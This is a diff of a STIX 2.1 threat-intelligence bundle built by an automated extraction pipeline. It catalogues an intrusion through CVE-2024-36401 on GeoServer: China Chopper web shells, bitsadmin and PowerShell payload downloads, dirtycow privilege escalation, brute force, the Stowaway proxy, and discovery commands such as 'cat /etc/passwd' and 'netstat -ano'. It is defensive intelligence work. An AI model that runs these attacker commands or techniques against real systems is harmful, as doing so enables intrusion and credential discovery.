@@ -1,13 +1,13 @@
 {
     "type": "bundle",
-    "id": "bundle--538efab8-ac9e-4bda-9ce3-cc1a2580223a",
+    "id": "bundle--4a4de90c-f59e-4fe8-a654-4ef036799432",
     "objects": [
         {
             "type": "identity",
             "spec_version": "2.1",
             "id": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.868442Z",
-            "modified": "2026-12-25T01:53:26.868442Z",
+            "created": "2026-12-27T12:31:14.141543Z",
+            "modified": "2026-12-27T12:31:14.141543Z",
             "name": "CTIParsor",
             "description": "Automated CTI extraction pipeline. Authored the objects in this bundle. created_by_ref refers to this pipeline as the intelligence author, not to the threat actor.",
             "identity_class": "system"
@@ -604,28 +604,14 @@
             "spec_version": "2.1",
             "id": "malware--c2d76c7d-94d5-5f08-afdd-26a1bbb2b3e2",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.811666Z",
+            "created": "2026-12-27T12:31:14.064458Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.811666Z",
+            "modified": "2026-12-27T12:31:14.064458Z",
             "name": "China Chopper",
             "description": "Mentioned in *sample-report*:\n\n> On each server, they uploaded (or attempted to upload) web shells such as China Chopper, along with scripts designed for remote access, persistence, command execution, and privilege escalation.\n\n> 0777EA1D01DAD6DC261A6B602205E2C8 \\| MD5 \\| Mid-July to early August 2024 \\| China Chopper Web Shell",
-            "malware_types": [
-                "webshell"
-            ],
             "is_family": true,
-            "capabilities": [
-                "persists-after-system-reboot"
-            ],
-            "x_ctiparsor_citations": {
-                "capabilities": {
-                    "persists-after-system-reboot": "On each server, they uploaded (or attempted to upload) web shells such as China Chopper, along with scripts designed for remote access, persistence, command execution, and privilege escalation."
-                },
-                "malware_types": {
-                    "webshell": "On each server, they uploaded (or attempted to upload) web shells such as China Chopper, along with scripts designed for remote access, persistence, command execution, and privilege escalation."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 6059,
@@ -646,11 +632,11 @@
             "spec_version": "2.1",
             "id": "tool--2e4ba43b-bc1e-5988-aaa4-9c731352ccf1",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.81184Z",
+            "created": "2026-12-27T12:31:14.064725Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.81184Z",
+            "modified": "2026-12-27T12:31:14.064725Z",
             "name": "Systeminfo",
             "description": "Mentioned in *sample-report*:\n\n> systeminfo",
             "x_ctiparsor_mentions": [
@@ -667,11 +653,11 @@
             "spec_version": "2.1",
             "id": "tool--0851ddbc-c87c-5d49-ab10-03c3897bfc4d",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.811937Z",
+            "created": "2026-12-27T12:31:14.064866Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.811937Z",
+            "modified": "2026-12-27T12:31:14.064866Z",
             "name": "BITSAdmin",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors used PowerShell \\[T1059.001\\] and bitsadmin getfile to download payloads \\[T1105\\].\n\n> The SOC responded to additional alerts when the cyber threat actors transferred 1.txt to the SQL Server through bitsadmin after attempting other LOTL techniques, such as leveraging PowerShell and certutil.\n\n> Ingress Tool Transfer \\| T1105 \\| The cyber threat actors used PowerShell and bitsadmin getfile to download payloads.",
             "x_ctiparsor_mentions": [
@@ -700,11 +686,11 @@
             "spec_version": "2.1",
             "id": "tool--a3c9e773-ade3-5d4f-9598-e45fc1a37038",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.812018Z",
+            "created": "2026-12-27T12:31:14.064974Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.812018Z",
+            "modified": "2026-12-27T12:31:14.064974Z",
             "name": "certutil",
             "description": "Mentioned in *sample-report*:\n\n> The SOC responded to additional alerts when the cyber threat actors transferred 1.txt to the SQL Server through bitsadmin after attempting other LOTL techniques, such as leveraging PowerShell and certutil.",
             "x_ctiparsor_mentions": [
@@ -721,11 +707,11 @@
             "spec_version": "2.1",
             "id": "tool--7084b19d-06aa-5f68-8488-22eb7db5a127",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.812092Z",
+            "created": "2026-12-27T12:31:14.06507Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.812092Z",
+            "modified": "2026-12-27T12:31:14.06507Z",
             "name": "ipconfig",
             "description": "Mentioned in *sample-report*:\n\n> ipconfig \\[T1016\\]\n\n> ipconfig /all\n\n> System Network Configuration Discovery \\| T1016 \\| The cyber threat actors used ipconfig to check GeoServer 1\u2019s and the SQL server\u2019s network configurations.",
             "x_ctiparsor_mentions": [
@@ -754,11 +740,11 @@
             "spec_version": "2.1",
             "id": "tool--e42c52b6-4485-5049-a75b-6d3a8fbfd6e7",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.812165Z",
+            "created": "2026-12-27T12:31:14.065162Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.812165Z",
+            "modified": "2026-12-27T12:31:14.065162Z",
             "name": "Tasklist",
             "description": "Mentioned in *sample-report*:\n\n> tasklist \\[T1057\\]\n\n> tasklist\n\n> Process Discovery \\| T1057 \\| The cyber threat actors used tasklist on the SQL server.",
             "x_ctiparsor_mentions": [
@@ -787,11 +773,11 @@
             "spec_version": "2.1",
             "id": "tool--e3253ad3-e0b7-50c1-a2ea-9fa2dbb6c33b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.81233Z",
+            "created": "2026-12-27T12:31:14.065251Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.81233Z",
+            "modified": "2026-12-27T12:31:14.065251Z",
             "name": "netstat",
             "description": "Mentioned in *sample-report*:\n\n> netstat -ano \\[T1049\\]\n\n> netstat -ano\n\n> System Network Connections Discovery \\| T1049 \\| The cyber threat actors executed commands such as netstat to obtain a listing of network connections to or from the systems they compromised.",
             "x_ctiparsor_mentions": [
@@ -820,11 +806,11 @@
             "spec_version": "2.1",
             "id": "tool--8b081a0f-5d93-5942-aa77-1802ce2038ff",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.812616Z",
+            "created": "2026-12-27T12:31:14.065341Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.812616Z",
+            "modified": "2026-12-27T12:31:14.065341Z",
             "name": "Ping",
             "x_ctiparsor_mentions": [
                 {
@@ -864,11 +850,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--74fc4b1d-7073-59c4-8866-122e798787f9",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.812968Z",
+            "created": "2026-12-27T12:31:14.065983Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.812968Z",
+            "modified": "2026-12-27T12:31:14.065983Z",
             "name": "Vulnerability Scanning",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors identified CVE-2024-36401 in the organization\u2019s public-facing GeoServer using Burp Suite Burp Scanner \\[T1595.002\\].\n\n> (Note: fscan is publicly available on GitHub and is capable of port scanning, fingerprinting, and web vulnerability detection\u2014among other functions.) Between July 15 and 31, 2024, the cyber threat actors conducted extensive network and vulnerability scanning using fscan and linux-exploit-suggester2.pl.\n\n> Their use of the -nobr and -nopoc flags for fscan indicated that this scan excluded brute forcing or vulnerability scanning, respectively.",
             "kill_chain_phases": [
@@ -909,11 +895,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--2dd777d7-6f63-5a5f-8a82-b07b8dc101ef",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.813313Z",
+            "created": "2026-12-27T12:31:14.066598Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.813313Z",
+            "modified": "2026-12-27T12:31:14.066598Z",
             "name": "Virtual Private Server",
             "description": "Mentioned in *sample-report*:\n\n> In one instance, they gained remote access to the organization\u2019s network and leveraged a commercially available virtual private server (VPS) from a cloud infrastructure provider \\[T1583.003\\].\n\n> Acquire Infrastructure: Virtual Private Server \\| T1583.003 \\| The cyber threat actors gained remote access to the victim\u2019s network using a desktop behind a virtual private server (VPS).",
             "kill_chain_phases": [
@@ -954,11 +940,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--9c791f68-2f7c-5afc-ad8e-f67307edefd6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.81352Z",
+            "created": "2026-12-27T12:31:14.066956Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.81352Z",
+            "modified": "2026-12-27T12:31:14.066956Z",
             "name": "Exploit Public-Facing Application",
             "description": "Mentioned in *sample-report*:\n\n> To gain initial access to GeoServer 1 and GeoServer 2, the cyber threat actors exploited CVE 2024-36401 \\[T1190\\].\n\n> Exploit Public-Facing Application \\| T1190 \\| The cyber threat actors exploited CVE 2024-36401 on two of the organization\u2019s public-facing GeoServers.",
             "kill_chain_phases": [
@@ -999,11 +985,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--e54e5745-ffa5-5173-9e49-ee81ee3069ee",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.81371Z",
+            "created": "2026-12-27T12:31:14.067256Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.81371Z",
+            "modified": "2026-12-27T12:31:14.067256Z",
             "name": "Web Shell",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors primarily used web shells \\[T1505.003\\] on internet-facing hosts, along with cron jobs (scheduled commands that run automatically at specified times) \\[T1053.003\\], and valid accounts \\[T1078\\] for persistence.\n\n> 0777EA1D01DAD6DC261A6B602205E2C8 \\| MD5 \\| Mid-July to early August 2024 \\| China Chopper Web Shell\n\n> feda15d3509b210cb05eacc22485a78c \\| MD5 \\| Mid-July to early August 2024 \\| Generic PHP Web Shell",
             "kill_chain_phases": [
@@ -1044,11 +1030,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--233f9a84-8292-58e0-89ac-0460f4cadba9",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.813894Z",
+            "created": "2026-12-27T12:31:14.067549Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.813894Z",
+            "modified": "2026-12-27T12:31:14.067549Z",
             "name": "Cron",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors primarily used web shells \\[T1505.003\\] on internet-facing hosts, along with cron jobs (scheduled commands that run automatically at specified times) \\[T1053.003\\], and valid accounts \\[T1078\\] for persistence.\n\n> Scheduled Task/Job: Cron \\| T1053.003 \\| The cyber threat actors established persistence through cron jobs.",
             "kill_chain_phases": [
@@ -1097,11 +1083,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--6d1b58a3-5555-5aeb-aafd-cb4954959403",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.814099Z",
+            "created": "2026-12-27T12:31:14.067868Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.814099Z",
+            "modified": "2026-12-27T12:31:14.067868Z",
             "name": "Valid Accounts",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors primarily used web shells \\[T1505.003\\] on internet-facing hosts, along with cron jobs (scheduled commands that run automatically at specified times) \\[T1053.003\\], and valid accounts \\[T1078\\] for persistence.\n\n> Valid Accounts \\| T1078 \\| The cyber threat actors used valid accounts for persistence.",
             "kill_chain_phases": [
@@ -1154,11 +1140,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--4f2e8995-12e3-503c-b19f-0d47e1d5a11a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.814311Z",
+            "created": "2026-12-27T12:31:14.068233Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.814311Z",
+            "modified": "2026-12-27T12:31:14.068233Z",
             "name": "Exploitation for Privilege Escalation",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors attempted to escalate privileges with the publicly available dirtycow tool \\[2\\], which can be used to exploit CVE-2016-5195 \\[CWE-362: \u201cRace Condition\u201d\\] \\[T1068\\].\n\n> Exploitation for Privilege Escalation \\| T1068 \\| The cyber threat actors attempted to exploit CVE-2016-5195 to escalate privileges.",
             "kill_chain_phases": [
@@ -1199,11 +1185,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--73037ae1-da58-5dc7-98d7-aa9afe2e128c",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.814481Z",
+            "created": "2026-12-27T12:31:14.068556Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.814481Z",
+            "modified": "2026-12-27T12:31:14.068556Z",
             "name": "Indirect Command Execution",
             "description": "Mentioned in *sample-report*:\n\n> To evade detection, the cyber threat actors employed indirect command execution via .php web shells and xp\\_cmdshell \\[T1202\\] and abused Background Intelligence Transfer Service (BITS) jobs \\[T1197\\].\n\n> Indirect Command Execution \\| T1202 \\| The cyber threat actors employed indirect command execution via web shells.",
             "kill_chain_phases": [
@@ -1244,11 +1230,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--e9addcd9-0630-59bf-94d3-684d045a1d4b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.81523Z",
+            "created": "2026-12-27T12:31:14.069144Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.81523Z",
+            "modified": "2026-12-27T12:31:14.069144Z",
             "name": "BITS Jobs",
             "description": "Mentioned in *sample-report*:\n\n> To evade detection, the cyber threat actors employed indirect command execution via .php web shells and xp\\_cmdshell \\[T1202\\] and abused Background Intelligence Transfer Service (BITS) jobs \\[T1197\\].\n\n> BITS Jobs \\| T1197 \\| The cyber threat actors abused BITS jobs.",
             "kill_chain_phases": [
@@ -1297,11 +1283,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--c5baca20-73a4-5bd9-b406-6ec05ed2de96",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.815516Z",
+            "created": "2026-12-27T12:31:14.06984Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.815516Z",
+            "modified": "2026-12-27T12:31:14.06984Z",
             "name": "Brute Force",
             "description": "Mentioned in *sample-report*:\n\n> Once inside the organization\u2019s network, the cyber threat actors primarily relied on brute force techniques \\[T1110\\] to obtain passwords for lateral movement and privilege escalation.\n\n> (Note: CISA observed endpoint logs that showed the cyber threat actors uploaded fscan to the compromised host and ran it against internal systems.) The actors then attempted to brute force login credentials for the exploited web services to gain remote access, achieve RCE, or move laterally.\n\n> Brute Force \\| T1110 \\| The cyber threat actors used brute force techniques to obtain login credentials for web services.",
             "kill_chain_phases": [
@@ -1342,11 +1328,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--008fde85-1ff7-5d96-91c1-1bb98f1d580b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.815691Z",
+            "created": "2026-12-27T12:31:14.070164Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.815691Z",
+            "modified": "2026-12-27T12:31:14.070164Z",
             "name": "Remote System Discovery",
             "description": "Mentioned in *sample-report*:\n\n> They performed ping sweeps of hosts within specific subnets \\[T1018\\] and downloaded the fscan tool \\[4\\] to scan the organization\u2019s network.\n\n> Remote System Discovery \\| T1018 \\| The cyber threat actors performed ping sweeps of hosts within specific subnets.",
             "kill_chain_phases": [
@@ -1387,11 +1373,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--e6aa85c2-6612-54a6-b440-f9a0c0ca1646",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.815859Z",
+            "created": "2026-12-27T12:31:14.070441Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.815859Z",
+            "modified": "2026-12-27T12:31:14.070441Z",
             "name": "System Network Configuration Discovery",
             "description": "Mentioned in *sample-report*:\n\n> ipconfig \\[T1016\\]\n\n> System Network Configuration Discovery \\| T1016 \\| The cyber threat actors used ipconfig to check GeoServer 1\u2019s and the SQL server\u2019s network configurations.",
             "kill_chain_phases": [
@@ -1432,11 +1418,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--4544cd91-4b0f-524d-aa26-1ca554350bf9",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816031Z",
+            "created": "2026-12-27T12:31:14.070848Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816031Z",
+            "modified": "2026-12-27T12:31:14.070848Z",
             "name": "System Network Connections Discovery",
             "description": "Mentioned in *sample-report*:\n\n> netstat -ano \\[T1049\\]\n\n> System Network Connections Discovery \\| T1049 \\| The cyber threat actors executed commands such as netstat to obtain a listing of network connections to or from the systems they compromised.",
             "kill_chain_phases": [
@@ -1477,11 +1463,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--72274b3f-9f40-5bbc-b7ec-327c9ff731f4",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816202Z",
+            "created": "2026-12-27T12:31:14.071226Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816202Z",
+            "modified": "2026-12-27T12:31:14.071226Z",
             "name": "Local Account",
             "description": "Mentioned in *sample-report*:\n\n> cat /etc/passwd \\[T1087.001\\]\n\n> Account Discovery: Local Account \\| T1087.001 \\| The cyber threat actors used cat /etc/passwd to discover local users.",
             "kill_chain_phases": [
@@ -1522,11 +1508,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--d6f7cbdd-188c-5618-a40d-eb149477cfa6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816457Z",
+            "created": "2026-12-27T12:31:14.071545Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816457Z",
+            "modified": "2026-12-27T12:31:14.071545Z",
             "name": "System Information Discovery",
             "description": "Mentioned in *sample-report*:\n\n> cat /etc/redhat-release \\[T1082\\]\n\n> System Information Discovery \\| T1082 \\| The cyber threat actors used cat /etc/redhat-release and cat /etc/os-release commands to get Red Hat Enterprise Linux (RHEL) and Linux operating system information.",
             "kill_chain_phases": [
@@ -1567,11 +1553,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--c7701200-e229-5ba1-b328-b1eff350737b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816659Z",
+            "created": "2026-12-27T12:31:14.071862Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816659Z",
+            "modified": "2026-12-27T12:31:14.071862Z",
             "name": "Network Service Discovery",
             "description": "Mentioned in *sample-report*:\n\n> Subsequently, they enumerated the internal network from GeoServer 1, identifying Secure Shell (SSH) listeners, File Transfer Protocol (FTP) servers, file servers, and web servers \\[T1046\\] by using the fscan tool.\n\n> Network Service Discovery \\| T1046 \\| The cyber threat actors used fscan to identify SSH listeners and FTP servers.",
             "kill_chain_phases": [
@@ -1612,11 +1598,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--bbb85236-d8e5-5dc8-b149-8ce15342fdac",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816832Z",
+            "created": "2026-12-27T12:31:14.072133Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816832Z",
+            "modified": "2026-12-27T12:31:14.072133Z",
             "name": "System Owner/User Discovery",
             "description": "Mentioned in *sample-report*:\n\n> whoami \\[T1033\\]\n\n> System Owner/User Discovery \\| T1033 \\| The cyber threat actors used whoami on the SQL server.",
             "kill_chain_phases": [
@@ -1657,11 +1643,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--61b7163a-be31-5451-a6ef-4c2fa21f3c77",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.816994Z",
+            "created": "2026-12-27T12:31:14.072552Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.816994Z",
+            "modified": "2026-12-27T12:31:14.072552Z",
             "name": "Process Discovery",
             "description": "Mentioned in *sample-report*:\n\n> tasklist \\[T1057\\]\n\n> Process Discovery \\| T1057 \\| The cyber threat actors used tasklist on the SQL server.",
             "kill_chain_phases": [
@@ -1702,11 +1688,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--1cbf6f84-28e3-5d69-a77f-57e56896d150",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817155Z",
+            "created": "2026-12-27T12:31:14.072897Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817155Z",
+            "modified": "2026-12-27T12:31:14.072897Z",
             "name": "File and Directory Discovery",
             "description": "Mentioned in *sample-report*:\n\n> dir c:\\\\ \\[T1083\\]\n\n> File and Directory Discovery \\| T1083 \\| The cyber threat actors used dir c:\\\\, dir d:\\\\, dir e:\\\\, and type c:\\\\ commands to identify files and directories on the SQL server.",
             "kill_chain_phases": [
@@ -1747,11 +1733,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--b4d20430-6a7e-59fd-b2e4-8d3f6be56a6a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817324Z",
+            "created": "2026-12-27T12:31:14.073181Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817324Z",
+            "modified": "2026-12-27T12:31:14.073181Z",
             "name": "PowerShell",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors used PowerShell \\[T1059.001\\] and bitsadmin getfile to download payloads \\[T1105\\].\n\n> The SOC responded to additional alerts when the cyber threat actors transferred 1.txt to the SQL Server through bitsadmin after attempting other LOTL techniques, such as leveraging PowerShell and certutil.\n\n> Command and Scripting Interpreter: PowerShell \\| T1059.001 \\| The cyber threat actors used PowerShell to download a payload.",
             "kill_chain_phases": [
@@ -1792,11 +1778,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--ae16eaf9-2344-57f1-b59f-aaebc86005f1",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817484Z",
+            "created": "2026-12-27T12:31:14.073452Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817484Z",
+            "modified": "2026-12-27T12:31:14.073452Z",
             "name": "Ingress Tool Transfer",
             "description": "Mentioned in *sample-report*:\n\n> The cyber threat actors used PowerShell \\[T1059.001\\] and bitsadmin getfile to download payloads \\[T1105\\].\n\n> Ingress Tool Transfer \\| T1105 \\| The cyber threat actors used PowerShell and bitsadmin getfile to download payloads.",
             "kill_chain_phases": [
@@ -1837,11 +1823,11 @@
             "spec_version": "2.1",
             "id": "attack-pattern--22a0e2ab-8197-5e7f-83f6-e5d17abacec1",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817714Z",
+            "created": "2026-12-27T12:31:14.073714Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817714Z",
+            "modified": "2026-12-27T12:31:14.073714Z",
             "name": "Proxy",
             "description": "Mentioned in *sample-report*:\n\n> They used Stowaway \\[5\\], a publicly available multi-level proxy tool, to establish C2 \\[T1090\\].\n\n> IOX proxy tool (iox.rar)\n\n> Stowaway proxy tool (agent, agent.tar, agent.zip, agentu.exe)",
             "kill_chain_phases": [
@@ -1882,11 +1868,11 @@
             "spec_version": "2.1",
             "id": "vulnerability--c7684c8b-db7f-5b53-8530-d566c1ca17f6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817877Z",
+            "created": "2026-12-27T12:31:14.074617Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817877Z",
+            "modified": "2026-12-27T12:31:14.074617Z",
             "name": "CVE-2024-36401",
             "external_references": [
                 {
@@ -1945,11 +1931,11 @@
             "spec_version": "2.1",
             "id": "vulnerability--c7a2266d-b236-5187-a8ef-3dbd864d8b7e",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.817994Z",
+            "created": "2026-12-27T12:31:14.074821Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.817994Z",
+            "modified": "2026-12-27T12:31:14.074821Z",
             "name": "CVE-2016-5195",
             "external_references": [
                 {
@@ -1990,24 +1976,16 @@
             "spec_version": "2.1",
             "id": "indicator--6f8611dd-6bff-5d07-b082-f7530eda2f33",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.820212Z",
+            "created": "2026-12-27T12:31:14.077587Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.820212Z",
+            "modified": "2026-12-27T12:31:14.077587Z",
             "name": "Malicious IoC: 0777ea1d01dad6dc261a6b602205e2c8",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = '0777ea1d01dad6dc261a6b602205e2c8']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "0777EA1D01DAD6DC261A6B602205E2C8 | MD5 | Mid-July to early August 2024 | China Chopper Web Shell"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18290,
@@ -2020,13 +1998,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--c51235c4-7c23-49e4-ad0e-093d4bc04d18",
+            "id": "relationship--3a71c125-dc68-4712-ad46-7ece14ee143f",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.824011Z",
+            "created": "2026-12-27T12:31:14.082298Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.824011Z",
+            "modified": "2026-12-27T12:31:14.082298Z",
             "relationship_type": "indicates",
